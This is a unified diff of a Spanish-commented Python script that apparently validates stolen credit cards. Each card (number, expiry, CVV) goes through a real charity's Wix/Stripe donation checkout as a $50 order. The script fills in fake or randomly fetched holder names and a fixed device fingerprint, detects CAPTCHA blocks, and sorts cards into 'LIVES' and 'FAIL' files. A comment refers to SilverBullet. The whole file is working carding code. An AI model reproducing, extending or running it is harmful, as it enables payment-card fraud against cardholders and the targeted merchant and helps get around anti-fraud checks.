@@ -1,10 +1,16 @@
 #!/usr/bin/env python3
 from datetime import datetime
+import gzip
 import json
 import os
 import sys
 import uuid
 import requests
+
+try:
+    import brotli
+except ImportError:
+    brotli = None
 
 if getattr(sys, "frozen", False):
     BASE_DIR = os.path.dirname(sys.executable)
@@ -40,282 +46,286 @@ def _extraer_lr(texto: str, izq: str, der: str) -> str:
     return texto[inicio:idx_der]
 
 
-def _parse_json_seguro(texto: str) -> dict:
-    if not texto:
-        return {}
+def _decodificar_resp(resp: requests.Response) -> str:
+    """Devuelve texto legible intentando descomprimir gzip/br si vienen comprimidos."""
+    raw = resp.content or b""
+    enc = (resp.headers.get("Content-Encoding") or "").lower()
+
+    if "br" in enc and brotli is not None and raw:
+        try:
+            raw = brotli.decompress(raw)
+        except Exception:
+            pass
+    elif "gzip" in enc and raw[:2] == b"\x1f\x8b":
+        try:
+            raw = gzip.decompress(raw)
+        except Exception:
+            pass
+
+    if raw:
+        try:
+            texto = raw.decode("utf-8", errors="replace")
+        except Exception:
+            texto = resp.text or ""
+    else:
+        texto = resp.text or ""
+
+    limpio = "".join(ch if (ch.isprintable() and ord(ch) < 65533) else " " for ch in texto)
+    return " ".join(limpio.split()).strip()
+
+
+def _buscar_clave_json(obj, clave: str) -> str:
+    """Busca una clave en cualquier nivel de un dict o list (como JSON parse en SilverBullet)."""
+    if isinstance(obj, dict):
+        if clave in obj and obj[clave] not in (None, ""):
+            return str(obj[clave])
+        for valor in obj.values():
+            encontrado = _buscar_clave_json(valor, clave)
+            if encontrado:
+                return encontrado
+    elif isinstance(obj, list):
+        for item in obj:
+            encontrado = _buscar_clave_json(item, clave)
+            if encontrado:
+                return encontrado
+    return ""
+
+
+def _extraer_descripcion_limpia(texto: str, status_code: int) -> str:
     try:
         data = json.loads(texto)
-        return data if isinstance(data, dict) else {}
+        if isinstance(data, dict):
+            app_err = ((data.get("details") or {}).get("applicationError") or {})
+            desc = (
+                data.get("description")
+                or app_err.get("description")
+                or data.get("message")
+                or ""
+            )
+            if desc:
+                return f"HTTP {status_code} | {str(desc).strip()}"
     except Exception:
-        return {}
-
-
-def _extraer_desc_wix(texto: str, fallback_status: int) -> str:
-    """Extrae description de la respuesta JSON tal como lo hace PARSE JSON 'description'."""
-    data = _parse_json_seguro(texto)
-    desc = data.get("description")
-    if not desc:
-        app_err = ((data.get("details") or {}).get("applicationError") or {})
-        desc = app_err.get("description") or data.get("message") or ""
-    if desc:
-        return str(desc).strip()
-    limpio = "".join(ch if (ch.isprintable() and ord(ch) < 65533) else " " for ch in (texto or ""))
-    limpio = " ".join(limpio.split()).strip()
-    return limpio[:160] if limpio else f"HTTP {fallback_status}"
+        pass
+    return f"HTTP {status_code} | {texto[:200]}" if texto else f"HTTP {status_code}"
 
 
 def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
     try:
-        cc_partes = linea_cc.split("|")
-        cc = cc_partes[0].strip()
-        mm = formatear_mes_1_digito(cc_partes[1])
-        yyyy = cc_partes[2].strip()
-        ccv = cc_partes[3].strip()
+        partes = linea_cc.strip().split("|")
+        cc = partes[0].strip()
+        mm = formatear_mes_1_digito(partes[1])
+        yyyy = partes[2].strip()
+        ccv = partes[3].strip()
         linea_envio = f"{cc}|{mm}|{yyyy}|{ccv}"
     except IndexError:
         return False, "Formato incorrecto en la línea de tarjeta"
 
-    session = requests.Session()
-    headers_base_157 = {
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36",
-        "Accept": "application/json, text/plain, */*",
-        "Accept-Language": "es-419,es;q=0.9",
-        "Accept-Encoding": "gzip, deflate",
-        "Sec-Ch-Ua": '"Chromium";v="157", "Not-A.Brand";v="99"',
-        "Sec-Ch-Ua-Mobile": "?0",
-        "Sec-Ch-Ua-Platform": '"Windows"',
-        "Priority": "u=1, i",
-    }
-    headers_chrome_80 = {
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
-        "Pragma": "no-cache",
-        "Accept": "*/*",
-        "Accept-Encoding": "gzip, deflate",
-    }
+    s = requests.Session()
 
     try:
-        # 1. get_token
-        resp_tok = session.get(
-            "https://www.ecopil.org/_api/v1/access-tokens",
-            headers=headers_chrome_80,
-            timeout=15
-        )
-        source_tok = resp_tok.text
-        tokencart = _extraer_lr(source_tok, '"intId":-666,"accessToken":"', '"},"')
-        tokee4444 = _extraer_lr(source_tok, '"intId":27,"accessToken":"', '"},"')
+        # #get_token REQUEST GET "https://www.ecopil.org/_api/v1/access-tokens"
+        headers_get_token = {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+            "Pragma": "no-cache",
+            "Accept": "*/*",
+        }
+        r_tok = s.get("https://www.ecopil.org/_api/v1/access-tokens", headers=headers_get_token, timeout=15)
+        src_tok = _decodificar_resp(r_tok)
+        tokencart = _extraer_lr(src_tok, '"intId":-666,"accessToken":"', '"},"')
+        tokee4444 = _extraer_lr(src_tok, '"intId":27,"accessToken":"', '"},"')
         if not tokee4444:
-            return False, "No se pudo obtener TOKEE4444"
+            return False, f"No se pudo obtener TOKEE4444 ({_extraer_descripcion_limpia(src_tok, r_tok.status_code)})"
 
-        # 2. GET_TOKEN_FINAL
-        calc_payload = json.dumps({"cartId": "8b68ca0b-0467-4859-9d7a-4911045c239c"})
-        calc_headers = {
-            **headers_base_157,
+        # #GET_TOKEN_FINAL REQUEST POST "https://www.ecopil.org/_api/cart-v2/v2/carts/8b68ca0b-0467-4859-9d7a-4911045c239c/calculate"
+        payload_calc = '{"cartId":"8b68ca0b-0467-4859-9d7a-4911045c239c"}'
+        headers_calc = {
             "Host": "www.ecopil.org",
-            "Content-Length": str(len(calc_payload)),
+            "Content-Length": str(len(payload_calc)),
             "X-Wix-Consistent": "sQrSaQAAAaIegHVb.7cb3358e:5",
             "X-Wix-Bi-Gateway": "environment=js-sdk,package-name=@wix/auto_sdk_ecom_cart-v-2,method-fqn=wix.ecom.cart.v2.CartService.CalculateCart,entity=wix.ecom.v2.cart",
             "Authorization": tokee4444,
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36",
             "X-Wix-Linguist": "es|es-mx|true|2f619a52-6386-4e90-ae3c-dbe41a8e00a4",
             "Content-Type": "application/json",
+            "Accept": "*/*",
             "Origin": "https://www.ecopil.org",
             "Sec-Fetch-Site": "same-origin",
             "Sec-Fetch-Mode": "cors",
             "Sec-Fetch-Dest": "empty",
             "Referer": "https://www.ecopil.org/_partials/wix-thunderbolt/dist/clientWorker.9c5468d5.bundle.min.js",
+            "Accept-Encoding": "gzip, deflate, br",
+            "Accept-Language": "es-419,es;q=0.9",
+            "Priority": "u=1, i",
         }
-        resp_calc = session.post(
+        r_calc = s.post(
             "https://www.ecopil.org/_api/cart-v2/v2/carts/8b68ca0b-0467-4859-9d7a-4911045c239c/calculate",
-            headers=calc_headers,
-            data=calc_payload,
-            timeout=15
+            headers=headers_calc,
+            data=payload_calc,
+            timeout=15,
         )
-        data_calc = _parse_json_seguro(resp_calc.text)
-        price_verification_token = str(data_calc.get("priceVerificationToken") or "")
+        src_calc = _decodificar_resp(r_calc)
+        try:
+            datos_calc = json.loads(src_calc)
+            price_verification_token = _buscar_clave_json(datos_calc, "priceVerificationToken")
+        except Exception:
+            price_verification_token = _extraer_lr(src_calc, '"priceVerificationToken":"', '"')
 
-        # 3. GEN_TOKEN_CC
-        gen_payload = json.dumps({
-            "cvv": ccv,
-            "creditCard": {
-                "number": cc,
-                "expiration": {
-                    "month": int(mm),
-                    "year": int(yyyy)
-                },
-                "additionalInformation": {
-                    "holderName": "juan perez lopez"
-                },
-                "billingAddress": {}
-            }
-        })
-        gen_headers = {
-            **headers_base_157,
+        # #GEN_TOKEN_CC REQUEST POST "https://cashier-pci.wixapps.net/_api/payment-gateway-web/tokenize/v2/tokens"
+        payload_gen = (
+            f'{{"cvv":"{ccv}","creditCard":{{"number":"{cc}","expiration":{{"month":{int(mm)},"year":{int(yyyy)}}},'
+            f'"additionalInformation":{{"holderName":"juan perez lopez"}},"billingAddress":{{}}}}}}'
+        )
+        headers_gen = {
             "Host": "cashier-pci.wixapps.net",
-            "Content-Length": str(len(gen_payload)),
+            "Content-Length": str(len(payload_gen)),
             "X-Wix-Brand": "wix",
+            "Sec-Ch-Ua-Platform": '"Windows"',
             "Authorization": tokee4444,
+            "Sec-Ch-Ua": '"Chromium";v="157", "Not-A.Brand";v="99"',
+            "Sec-Ch-Ua-Mobile": "?0",
             "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%226979c8f3-3d07-4e4a-af98-f893132d521c%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%2C%22currency%22%3A%22MXN%22%7D",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36",
+            "Accept": "application/json, text/plain, */*",
             "Content-Type": "application/json",
             "Origin": "https://cashier-pci.wixapps.net",
             "Sec-Fetch-Site": "same-origin",
             "Sec-Fetch-Mode": "cors",
             "Sec-Fetch-Dest": "empty",
             "Referer": "https://cashier-pci.wixapps.net/card-form?locale=es&providerId=com.stripe&parentOrigin=https%3A%2F%2Fwww.ecopil.org&msid=390faaee-dafd-48eb-a4bc-38baeef05eb0&visitorId=f185bf8d-ff34-4f1b-b0ef-5e035180e55f&siteOwnerId=0a044b16-e087-4261-a5d3-460a61680769",
+            "Accept-Encoding": "gzip, deflate, br",
+            "Accept-Language": "es-419,es;q=0.9",
+            "Priority": "u=1, i",
             "Connection": "keep-alive",
         }
-        resp_gen = session.post(
+        r_gen = s.post(
             "https://cashier-pci.wixapps.net/_api/payment-gateway-web/tokenize/v2/tokens",
-            headers=gen_headers,
-            data=gen_payload,
-            timeout=15
+            headers=headers_gen,
+            data=payload_gen,
+            timeout=15,
         )
-        source_gen = resp_gen.text
+        src_gen = _decodificar_resp(r_gen)
 
         if (
-            '{"message":"Unexpected Payments exception","details":{}}' in source_gen
-            or '{"message":"Could not parse JSON","details":{}}' in source_gen
+            '{"message":"Unexpected Payments exception","details":{}}' in src_gen
+            or '{"message":"Could not parse JSON","details":{}}' in src_gen
         ):
             msg_gen = "CUSTOM: Payments exception / parse error"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_gen}\n")
             return False, msg_gen
 
-        if '{"token":{"token":"' not in source_gen:
-            msg_err = _extraer_desc_wix(source_gen, resp_gen.status_code)
+        if '{"token":{"token":"' not in src_gen:
+            msg_err = _extraer_descripcion_limpia(src_gen, r_gen.status_code)
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_err}\n")
             return False, msg_err
 
-        token_cc = _extraer_lr(source_gen, '{"token":{"token":"', '","')
-        if not token_cc:
+        token = _extraer_lr(src_gen, '{"token":{"token":"', '","')
+        if not token:
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | Token CC vacío\n")
             return False, "Token CC vacío"
 
-        # 4. get_visitor_id
+        # #idd2 FUNCTION GenerateGUID -> VAR "idd2"
         idd2 = str(uuid.uuid4())
-        resp_vis = session.get(
-            f"https://www.ecopil.org/_api/v1/access-tokens?cacheBust={idd2}",
-            headers=headers_chrome_80,
-            timeout=15
-        )
-        data_vis = _parse_json_seguro(resp_vis.text)
-        visitor_id2 = str(data_vis.get("visitorId") or "")
 
-        # 5. GET_NAME
-        first_name = "Juan"
-        last_name = "Perez"
+        # #get_visitor_id REQUEST GET "https://www.ecopil.org/_api/v1/access-tokens?cacheBust=<idd2>"
+        headers_vis = {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+            "Pragma": "no-cache",
+            "Accept": "*/*",
+        }
+        r_vis = s.get(f"https://www.ecopil.org/_api/v1/access-tokens?cacheBust={idd2}", headers=headers_vis, timeout=15)
+        src_vis = _decodificar_resp(r_vis)
         try:
-            resp_name = session.get(
-                "https://randomuser.me/api/?nat=es",
-                headers=headers_chrome_80,
-                timeout=10
-            )
-            results_name = _parse_json_seguro(resp_name.text).get("results", [])
-            if results_name:
-                nombre_obj = results_name[0].get("name", {})
-                first_name = nombre_obj.get("first", first_name)
-                last_name = nombre_obj.get("last", last_name)
+            visitor_id2 = json.loads(src_vis).get("visitorId", "")
+        except Exception:
+            visitor_id2 = ""
+
+        # #GET_NAME REQUEST GET "https://randomuser.me/api/?nat=es"
+        headers_name = {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+            "Pragma": "no-cache",
+            "Accept": "*/*",
+        }
+        r_name = s.get("https://randomuser.me/api/?nat=es", headers=headers_name, timeout=10)
+        src_name = _decodificar_resp(r_name)
+        first, last = "", ""
+        try:
+            res_n = json.loads(src_name).get("results", [])
+            if res_n:
+                first = res_n[0].get("name", {}).get("first", "")
+                last = res_n[0].get("name", {}).get("last", "")
         except Exception:
             pass
 
-        holder_name = f"{first_name} {last_name}".lower()
-
-        # 6. TOKEN_V2 (payment-details)
-        pay_details_payload = json.dumps({
-            "details": {
-                "paymentMethod": "creditCard",
-                "billingAddress": {},
-                "redirectTarget": "EMBEDDED",
-                "installments": 1,
-                "card": {
-                    "numberToken": token_cc,
-                    "securityCodeToken": token_cc,
-                    "holderName": "edgar lopez",
-                    "expiryMonth": int(mm),
-                    "expiryYear": int(yyyy)
-                },
-                "buyerInfo": {
-                    "buyerId": visitor_id2,
-                    "buyerLanguage": "es"
-                },
-                "clientInfo": {
-                    "deviceFingerprint": "1fffc3f1c05eca4eb6255ae6ff1d3873"
-                }
-            }
-        })
-        pay_details_headers = {
-            **headers_base_157,
+        # #TOKEN_V2 REQUEST POST "https://www.ecopil.org/_api/payment-services-web/payments/v2/payment-details"
+        payload_tv2 = (
+            f'{{"details":{{"paymentMethod":"creditCard","billingAddress":{{}},"redirectTarget":"EMBEDDED","installments":1,'
+            f'"card":{{"numberToken":"{token}","securityCodeToken":"{token}","holderName":"edgar lopez",'
+            f'"expiryMonth":{int(mm)},"expiryYear":{int(yyyy)}}},'
+            f'"buyerInfo":{{"buyerId":"{visitor_id2}","buyerLanguage":"es"}},'
+            f'"clientInfo":{{"deviceFingerprint":"1fffc3f1c05eca4eb6255ae6ff1d3873"}}}}}}'
+        )
+        headers_tv2 = {
             "Host": "www.ecopil.org",
-            "Content-Length": str(len(pay_details_payload)),
+            "Content-Length": str(len(payload_tv2)),
             "X-Wix-Brand": "wix",
+            "Sec-Ch-Ua-Platform": '"Windows"',
             "Authorization": tokee4444,
             "X-Xsrf-Token": "1795808007|b3EcUGuubvvB",
+            "Sec-Ch-Ua": '"Chromium";v="157", "Not-A.Brand";v="99"',
+            "Sec-Ch-Ua-Mobile": "?0",
             "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%2257b37c76-d128-476c-9949-f375e9a198d1%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%2C%22currency%22%3A%22MXN%22%7D",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36",
+            "Accept": "application/json, text/plain, */*",
             "Content-Type": "application/json",
             "Origin": "https://www.ecopil.org",
             "Sec-Fetch-Site": "same-origin",
             "Sec-Fetch-Mode": "cors",
             "Sec-Fetch-Dest": "empty",
             "Referer": "https://www.ecopil.org/checkout?checkoutId=d3ee52e4-2725-4979-9674-d475eadaaf52&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%2526campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true",
+            "Accept-Encoding": "gzip, deflate, br",
+            "Accept-Language": "es-419,es;q=0.9",
+            "Priority": "u=1, i",
         }
-        resp_details = session.post(
+        r_tv2 = s.post(
             "https://www.ecopil.org/_api/payment-services-web/payments/v2/payment-details",
-            headers=pay_details_headers,
-            data=pay_details_payload,
-            timeout=15
+            headers=headers_tv2,
+            data=payload_tv2,
+            timeout=15,
         )
-        source_details = resp_details.text or ""
-        if (
-            "CAPTCHA_REQUIRED" in source_details
-            or "captchaToken is required" in source_details
-            or resp_details.status_code == 403
-        ):
-            msg_cap = f"CAPTCHA REQUIRED: {_extraer_desc_wix(source_details, resp_details.status_code)}"
+        src_tv2 = _decodificar_resp(r_tv2)
+        if "CAPTCHA_REQUIRED" in src_tv2 or "captchaToken is required" in src_tv2 or r_tv2.status_code == 403:
+            msg_cap = f"CAPTCHA REQUIRED | {_extraer_descripcion_limpia(src_tv2, r_tv2.status_code)}"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_cap}\n")
             return False, msg_cap
 
-        data_details = _parse_json_seguro(source_details)
-        details_id = str(data_details.get("detailsId") or "")
+        try:
+            details_id = json.loads(src_tv2).get("detailsId", "")
+        except Exception:
+            details_id = ""
         if not details_id:
-            msg_det = f"Sin detailsId: {_extraer_desc_wix(source_details, resp_details.status_code)}"
+            msg_det = f"Sin detailsId | {_extraer_descripcion_limpia(src_tv2, r_tv2.status_code)}"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_det}\n")
             return False, msg_det
 
-        # 7. CARRO_TOKEN ($50 ONE_TIME)
-        cart_payload = json.dumps({
-            "cart": {
-                "settings": {
-                    "lockGiftCard": True,
-                    "lockCouponCode": True
-                },
-                "source": {
-                    "channelType": "OTHER_PLATFORM"
-                }
-            },
-            "catalogItems": [
-                {
-                    "catalogReference": {
-                        "appId": "333b456e-dd48-4d6b-b32b-9fd48d74e163",
-                        "catalogItemId": "2c882aa1-c6c2-4e62-b524-c300209c357f",
-                        "options": {
-                            "amount": 50,
-                            "frequency": "ONE_TIME"
-                        }
-                    },
-                    "quantity": 1
-                }
-            ]
-        })
-        cart_headers = {
-            **headers_base_157,
+        # #CARRO_TOKEN REQUEST POST "https://www.ecopil.org/_api/cart-v2/v2/carts"
+        payload_cart = (
+            '{"cart":{"settings":{"lockGiftCard":true,"lockCouponCode":true},"source":{"channelType":"OTHER_PLATFORM"}},'
+            '"catalogItems":[{"catalogReference":{"appId":"333b456e-dd48-4d6b-b32b-9fd48d74e163",'
+            '"catalogItemId":"2c882aa1-c6c2-4e62-b524-c300209c357f","options":{"amount":50,"frequency":"ONE_TIME"}},"quantity":1}]}'
+        )
+        headers_cart = {
             "Host": "www.ecopil.org",
-            "Content-Length": str(len(cart_payload)),
+            "Content-Length": str(len(payload_cart)),
             "X-Wix-Brand": "wix",
-            "Authorization": tokencart or tokee4444,
+            "Authorization": tokencart,
             "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%224d432572-9526-4dab-b1e7-b4f017dd0b50%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%7D",
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36",
+            "Accept": "application/json, text/plain, */*",
             "X-Wix-Linguist": "es|es-mx|true|390faaee-dafd-48eb-a4bc-38baeef05eb0",
             "Content-Type": "application/json",
             "Origin": "https://www.ecopil.org",
@@ -323,65 +333,63 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             "Sec-Fetch-Mode": "cors",
             "Sec-Fetch-Dest": "empty",
             "Referer": "https://www.ecopil.org/_partials/wix-thunderbolt/dist/clientWorker.395ab825.bundle.min.js",
+            "Accept-Encoding": "gzip, deflate, br",
+            "Accept-Language": "es-419,es;q=0.9",
+            "Priority": "u=1, i",
         }
-        resp_cart = session.post(
-            "https://www.ecopil.org/_api/cart-v2/v2/carts",
-            headers=cart_headers,
-            data=cart_payload,
-            timeout=15
-        )
-        carro_tok = _extraer_lr(resp_cart.text, '{"id":"', '","createdDate"')
+        r_cart = s.post("https://www.ecopil.org/_api/cart-v2/v2/carts", headers=headers_cart, data=payload_cart, timeout=15)
+        src_cart = _decodificar_resp(r_cart)
+        carro_tok = _extraer_lr(src_cart, '{"id":"', '","createdDate"')
 
-        # 8. TESTEAR_CC (place-order)
-        place_payload = json.dumps({
-            "cartId": carro_tok,
-            "priceVerificationToken": price_verification_token,
-            "paymentToken": details_id,
-            "redirectUrls": {
-                "errorUrl": f"https://www.eorg/checkout?checkoutId={carro_tok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=error",
-                "cancelUrl": f"https://www.ecopil.org/checkout?checkoutId={carro_tok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=cancel",
-                "successUrl": "https://www.ecopil.org/donation-thank-you-page/?orderid={orderId}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f",
-                "pendingUrl": "https://www.ecopil.org/donation-thank-you-page/?orderid={orderId}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f"
-            },
-            "savePaymentMethod": False,
-            "delayCapture": False
-        })
-        place_headers = {
-            **headers_base_157,
+        # #TESTEAR_CC REQUEST POST "https://www.ecopil.org/_api/cart-v2/v2/carts/<CARROTOK>/place-order"
+        payload_place = (
+            f'{{"cartId":"{carro_tok}","priceVerificationToken":"{price_verification_token}","paymentToken":"{details_id}",'
+            f'"redirectUrls":{{"errorUrl":"https://www.eorg/checkout?checkoutId={carro_tok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=error",'
+            f'"cancelUrl":"https://www.ecopil.org/checkout?checkoutId={carro_tok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=cancel",'
+            f'"successUrl":"https://www.ecopil.org/donation-thank-you-page/?orderid={{orderId}}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f",'
+            f'"pendingUrl":"https://www.ecopil.org/donation-thank-you-page/?orderid={{orderId}}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f"}},'
+            f'"savePaymentMethod":false,"delayCapture":false}}'
+        )
+        headers_place = {
             "Host": "www.ecopil.org",
-            "Content-Length": str(len(place_payload)),
+            "Content-Length": str(len(payload_place)),
             "X-Time-Budget": "30000",
             "X-Wix-Bi-Gateway": "environment=js-sdk,package-name=@wix/auto_sdk_ecom_cart-v-2,method-fqn=wix.ecom.cart.v2.CartService.PlaceOrder,entity=wix.ecom.v2.cart",
             "Authorization": tokee4444,
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36",
             "X-Wix-Linguist": "es|es-mx|true|2f619a52-6386-4e90-ae3c-dbe41a8e00a4",
             "Content-Type": "application/json",
+            "Accept": "*/*",
             "Origin": "https://www.ecopil.org",
             "Sec-Fetch-Site": "same-origin",
             "Sec-Fetch-Mode": "cors",
             "Sec-Fetch-Dest": "empty",
             "Referer": "https://www.ecopil.org/_partials/wix-thunderbolt/dist/clientWorker.9c5468d5.bundle.min.js",
+            "Accept-Encoding": "gzip, deflate, br",
+            "Accept-Language": "es-419,es;q=0.9",
+            "Priority": "u=1, i",
         }
-        resp_place = session.post(
+        r_place = s.post(
             f"https://www.ecopil.org/_api/cart-v2/v2/carts/{carro_tok}/place-order",
-            headers=place_headers,
-            data=place_payload,
-            timeout=20
+            headers=headers_place,
+            data=payload_place,
+            timeout=20,
         )
-        source_place = resp_place.text or ""
-        description = _extraer_desc_wix(source_place, resp_place.status_code)
+        src_place = _decodificar_resp(r_place)
+        detalle = _extraer_descripcion_limpia(src_place, r_place.status_code)
 
         if (
-            '"completed":true}' in source_place.replace(" ", "").lower()
-            or '"completed":true' in source_place.lower()
-            or "paymentResponseToken" in source_place
+            '"completed":true}' in src_place.replace(" ", "").lower()
+            or '"completed":true' in src_place.lower()
+            or "paymentResponseToken" in src_place
         ):
             with open(LIVES_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | {description}\n")
-            return True, description
+                f.write(f"{linea_envio} | {detalle}\n")
+            return True, detalle
 
         with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-            f.write(f"{linea_envio} | {description}\n")
-        return False, description
+            f.write(f"{linea_envio} | {detalle}\n")
+        return False, detalle
 
     except Exception as e:
         err_msg = f"Error en STRIPE CHARGER $50: {e}"
